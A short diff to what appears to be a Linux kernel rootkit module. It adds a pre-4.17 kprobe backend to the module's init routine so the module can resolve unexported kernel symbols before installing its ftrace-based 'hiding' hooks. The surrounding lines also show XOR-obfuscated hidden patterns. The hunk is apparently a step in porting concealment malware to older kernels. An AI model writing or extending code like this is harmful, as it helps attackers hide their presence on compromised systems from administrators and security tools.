@@ -141,6 +141,11 @@ static int __init nch_init(void)
     /* Decode XOR-obfuscated hidden patterns before any hiding hook. */
     nch_decode_patterns();
 
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+    /* v8.6 (P5): pre-4.17 kprobe backend — resolve current_kprobe +
+     * __per_cpu_offset (unexported) before any fh_install_* runs. */
+    nch_kprobe_backend_init();
+#endif
     /* register_kprobe snapshot happens inside sd_bootstrap_kprobe_hook
      * (direct addr — resolve_sym can't run before the bootstrap hook). */
 
